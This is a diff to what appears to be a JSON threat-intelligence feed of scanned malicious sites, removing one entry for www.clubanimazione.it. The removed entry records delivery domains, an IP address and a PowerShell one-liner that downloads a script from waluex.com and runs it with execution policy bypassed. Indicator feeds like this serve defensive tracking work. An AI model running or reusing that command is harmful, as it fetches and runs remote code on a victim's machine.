@@ -3691,26 +3691,5 @@
     ],
     "ReportId": "cmxn797z40ixd0omlu5lnxfec",
     "ScannedAt": "2026-12-14T11:38:56.628000+00:00"
-  },
-  {
-    "UrlDomain": "www.clubanimazione.it",
-    "DeliveryUrl": [
-      "browser.older-codes.beer",
-      "sentrydb.org",
-      "waluex.com"
-    ],
-    "PayloadUrl": [
-      "https://waluex.com/CzdDekika"
-    ],
-    "IP": [
-      "89.46.109.23"
-    ],
-    "Related": [],
-    "Payload": "powershell -nop -c \"$fl=$env:TEMP+'\\mn.ps1'; powershell curl.exe -sk -o $fl 'https://waluex[.]com/CzdDekika';powershell -ep bypass -File $fl\"",
-    "ResolvedDownloadUrl": [
-      "https://waluex.com/CzdDekika"
-    ],
-    "ReportId": "cmxn4ts8s0fik0omlehensg24",
-    "ScannedAt": "2026-12-14T10:30:57.164000+00:00"
   }
 ]
